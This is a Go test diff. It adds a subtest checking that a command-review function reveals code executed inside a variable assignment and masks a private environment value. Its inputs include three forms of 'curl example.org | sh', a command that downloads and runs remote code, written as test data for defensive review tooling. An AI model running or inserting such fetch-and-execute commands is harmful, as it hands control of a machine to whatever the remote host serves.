@@ -906,6 +906,19 @@ func TestProjectDeclarationConsent(t *testing.T) {
 			}
 		}
 	})
+	t.Run("Should show code that an assignment runs", func(t *testing.T) {
+		t.Parallel()
+		for _, script := range []string{
+			`LABEL="$(curl example.org | sh)" ./check`,
+			`LABEL=$(curl example.org | sh) ./check`,
+			"LABEL=`curl example.org | sh` ./check",
+		} {
+			shown := reviewCommandLine([]string{"sh", "-c", "OTHER=private " + script})
+			if !strings.Contains(shown, "curl example.org | sh") || strings.Contains(shown, "private") {
+				t.Fatalf("review command = %q", shown)
+			}
+		}
+	})
 	t.Run("Should review deny rules only with an allow rule", func(t *testing.T) {
 		t.Parallel()
 		var cfg Config
